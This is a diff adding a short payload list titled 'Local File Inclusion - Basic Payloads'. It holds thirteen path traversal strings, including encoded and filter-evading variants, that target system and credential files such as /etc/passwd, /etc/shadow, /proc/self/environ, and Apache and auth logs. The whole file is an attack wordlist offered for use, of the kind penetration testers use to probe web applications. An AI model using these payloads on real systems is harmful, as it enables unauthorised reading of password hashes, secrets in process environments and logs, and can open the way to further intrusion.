@@ -1,0 +1,13 @@
+# Local File Inclusion - Basic Payloads
+../../../etc/passwd
+....//....//....//etc/passwd
+..%2f..%2f..%2fetc%2fpasswd
+/etc/passwd
+../../../../etc/passwd
+../../../etc/shadow
+../../../etc/hosts
+../../../proc/version
+../../../proc/self/environ
+../../../var/log/apache2/access.log
+../../../var/log/apache2/error.log
+../../../var/log/auth.log
